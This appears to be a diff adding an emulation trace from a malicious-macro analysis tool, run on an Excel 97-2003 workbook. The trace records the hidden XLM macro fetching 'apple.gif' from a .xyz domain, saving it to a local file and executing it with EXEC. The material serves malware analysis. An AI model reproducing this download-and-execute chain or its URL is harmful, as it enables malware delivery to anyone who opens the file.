@@ -1,0 +1,15 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc3!AU11
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc3!AU11
+XLM:AU13                                         , FullEvaluation    , FORMULA("",Doc1!A110)
+XLM:AU14                                         , FullEvaluation    , FORMULA("",Doc1!A111)
+XLM:AU15                                         , FullEvaluation    , FORMULA("",Doc1!A112)
+XLM:AU16                                         , FullEvaluation    , FORMULA("http://wyhfi19vkwt03hcrle.xyz/apple.gif",Doc1!A113)
+XLM:AU17                                         , FullEvaluation    , FORMULA("",Doc1!A115)
+XLM:AU18                                         , FullEvaluation    , FORMULA("",Doc1!A116)
+XLM:AU22                                         , HostAction        , CALL("","","",,"http://wyhfi19vkwt03hcrle.xyz/apple.gif","..\askgdrgh.yju",,)
+XLM:AU24                                         , FullEvaluation    , Doc1!AJ5()
+XLM:AJ5                                          , HostAction        , EXEC("2 ..\askgdrgh.yju")
+XLM:AJ5                                          , FullEvaluation    , Doc2!A100()
+XLM:AJ5                                          , FullEvaluation    , true
+XLM:A100                                         , End               , HALT()
